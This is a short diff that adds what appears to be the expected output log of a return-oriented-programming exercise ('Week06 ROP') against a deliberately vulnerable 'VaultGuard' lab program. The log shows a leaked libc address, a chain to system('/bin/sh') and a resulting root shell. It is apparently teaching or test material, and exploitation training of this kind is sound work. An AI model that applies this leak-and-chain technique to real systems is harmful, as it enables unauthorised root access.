@@ -1,0 +1,11 @@
+[leak] _IO_2_1_stdout_ = 0x7fffff7b3780  → libc_base = 0x7fffff598000
+[chain] system(0x7fffff5e8d00) rdi="/bin/sh"(0x404060) align=1
+=====================================================
+        VaultGuard RTL Appliance  (Week06 ROP)       
+=====================================================
+ [hint] libc anchor (stdout) : 0x7fffff7b3780
+ [hint] '/bin/sh' string     : 0x404060
+payload > === PWNED BY ROP: shell is running ===
+uid=0(root) gid=0(root) groups=0(root)
+Linux f39acbe993e9 7.2.12-orbstack-00394-gbecdd6130068 #1 SMP PREEMPT Thu Oct 22 22:17:17 UTC 2026 x86_64 GNU/Linux
+=== end of attacker commands ===
